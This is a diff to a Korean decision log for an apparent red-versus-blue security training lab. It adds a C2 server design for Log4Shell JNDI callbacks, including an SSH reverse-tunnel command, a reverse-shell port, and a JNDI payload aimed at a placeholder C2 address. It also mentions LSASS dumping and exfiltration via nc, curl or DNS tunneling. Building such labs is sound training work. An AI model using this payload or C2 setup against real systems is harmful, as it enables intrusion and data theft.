@@ -54,6 +54,7 @@ flowchart LR
 | D-29 | 지원 AI 도구 | Claude Code·Gemini CLI·Codex가 같은 `AGENTS.md`를 읽게 함: Codex는 직접, Claude Code는 `CLAUDE.md`(`@AGENTS.md`), Gemini CLI는 `GEMINI.md`(`@./AGENTS.md`). Gemini는 `.gemini/settings.json`의 `context.fileName` 대신 import 방식 채택. `AGENTS.md`는 30KB 이하 유지 | Gemini `context.fileName` 설정 방식, 도구별 규칙 파일 따로 작성 | 사용자 요청(2026-12-05). 근거: Gemini CLI 문서(신뢰하지 않는 폴더에서는 프로젝트 `.gemini/settings.json`을 읽지 않음, `@` import 지원), Codex 문서(Git 루트→실행 위치로 `AGENTS.md` 탐색, 기본 32KiB 제한) |
 | D-30 | 팀 역할 체계 | 기능 단위 역할 코드 12개(R-PM·DOC·AWS·NET·WIN·DB·SIEM·AI·ATK·DFIR·REM·ISMS) + R-ALL, 파트마다 정·부 담당, WBS 작업과 문서 머리말 양쪽에 배정. 사람 이름은 `wbs-schedule.md` §1에만 쓴다 | 역할 코드 4개(R-CLD·ONP·SOC·ATK), README R&R 표 | 사용자 확정(2026-12-05). 코드 목록은 사용자 승인 11개에 산출물 5~7·컴플라이언스 정 담당을 담기 위해 R-ISMS를 추가 |
 | D-31 | AI 노드 설계 | `SKY-AI01` = 노트북 C(ASUS TUF A14 `FA401UU-RG032`)에 Ubuntu 24.04 직접 설치(VM 아님), USB 유선랜 `10.20.40.20`. 입력은 Wazuh `alerts.json` 단일(SSH/SCP 22, 인덱서 9200 미사용), S3 증거 로그는 AI 입력 제외. Ollama 모델 `skylogis-qwen3:8b`·`skylogis-exaone:7.8b`·`skylogis-fsec:8b`(Foundation-Sec 1.1), `num_gpu 99`. D-15의 노트북 C 호스트 주소 `10.20.40.203`은 폐기 | 인덱서 `ai_reader` 9200 조회, 노트북 C VM + 호스트 `.203`, 모델 미정(O-09) | 원본 05 세부계획서 V1.2·06 가이드·07 실측 기록(사용자 제공 2026-12-05) |
+| D-32 | 1단계 JNDI 콜백 수신 경로 (C2 EC2) | 전용 C2 EC2(`skylogis-c2-ec2`, `t3.micro`, Ubuntu 24.04, 8 GB) `skylogis-pub-2a` 서브넷, EIP 할당. Kali → C2 EC2 SSH 리버스 터널(`ssh -R 1389:localhost:1389 -R 8888:localhost:8888 -R 4444:localhost:4444 ubuntu@<C2_EIP>`), 웹 EC2 → C2 EC2는 VPC 로컬 경로(`10.30.0.0/16 → local`). SG `skylogis-c2-sg`: 인바운드 SSH 22 ← Kali IP `/32`, 1389·8888·4444 ← `skylogis-web-sg`. `sshd_config`에 `GatewayPorts yes`. IAM 역할 없음. JNDI 페이로드 `${jndi:ldap://<C2_PRIVATE_IP>:1389/...}`. 실습 종료 후 즉시 terminate | 교육장 공유기 포트포워딩(NAT 뒤 Kali 직접 수신 불가), 핫스팟 공인 IP(불안정), GW EC2 경유(VPN 전용 역할 훼손), Kali를 WireGuard 피어로 추가(관제망·공격망 경계 훼손) | 사용자 확정(2026-12-05). APT 공격자가 자체 C2 인프라를 운영하는 현실적 시나리오에 가장 부합 |
 
 ## 2. 미정 사항 (O-xx) — 담당자 확정 필요
 
@@ -76,7 +77,7 @@ stateDiagram-v2
 | O-03 | 피싱 수신 직원 (`SKY-PC01` 사용자) | R-ATK | 경영지원팀 `EMP-013`~`EMP-017` 중 1명 | `accounts-registry`, `stage2` | 미정 |
 | O-04 | 업무 PC에서 LSASS 덤프에 필요한 로컬 관리자 권한 확보 경로 | R-ATK + R-WIN | ① `GG_ITOps`(→ `EMP-011`)가 PC 로컬 Administrators ② 수신 직원에게 로컬 관리자 부여(설정 미흡) ③ IT 관리자 도메인 세션 잔존 | `stage3`, `onprem-workstation-sky-pc01` | 미정 |
 | O-05 | 모기업 제출 결산 파일 위치·제출 경로 | R-ATK | ① `\\SKY-DC01\Finance` 공유 폴더 ② `SKY-PC01` 로컬 ③ 메일 첨부 발송 모사 | `stage4`, `integrity-wateringhole` | 미정 |
-| O-06 | 1단계 JNDI 콜백(LDAP 1389·HTTP·리버스셸) 수신 경로 — Kali가 교육장 NAT 뒤에 있음 | R-ATK + R-AWS | 교육장 공유기 포트포워딩 / 휴대폰 핫스팟 공인 IP / 기타. AWS 중계 EC2는 미사용 확정 | `stage1`, `cloud-aws-web-dmz` | 미정 |
+| O-06 | 1단계 JNDI 콜백(LDAP 1389·HTTP·리버스셸) 수신 경로 — Kali가 교육장 NAT 뒤에 있음 | R-ATK + R-AWS | — | `stage1`, `cloud-aws-web-dmz` | 종결 → D-32 |
 | O-07 | 5단계 유출 채널 (`nc` / `curl` / DNS 터널링) 출발 호스트·도착지 | R-ATK | O-02 결정에 종속 | `stage5`, `suricata-wazuh-rules` | 미정 |
 | O-08 | `SKY-PC01`·`SKY-DC01` Microsoft Defender 상태 | R-WIN | 실시간 보호 끔(설정 미흡 재현) / 실습 폴더 예외 / 유지 후 우회 없음(재현 불가 위험) | `onprem-workstation-sky-pc01`, `stage2~3` | 미정 |
 | O-09 | 노트북 C 사양 및 로컬 LLM 모델 | R-AI | 사양 확인 후 7B~14B 양자화 모델 선정 | `04-ai` | 종결 → D-31 |
@@ -108,3 +109,4 @@ stateDiagram-v2
 | 2026-12-05 | D-27 S-06 문구 명확화, D-28 AGENTS 정본화·CLAUDE.md·AI 커밋 권한, O 표에 상태 열 추가 | 문서 담당 |
 | 2026-12-05 | D-29 Claude Code·Gemini CLI·Codex 공통 규칙 적용 (`GEMINI.md` 추가) | 문서 담당 |
 | 2026-12-05 | D-30 팀 역할 재설계(O-10 종결), D-31 AI 노드 설계 반영(O-09 종결, 원본 05·06·07 문서 반영) | R-DOC |
+| 2026-12-05 | D-32 C2 EC2 콜백 경로 확정(O-06 종결): 전용 `skylogis-c2-ec2` + SSH 리버스 터널 | R-DOC |
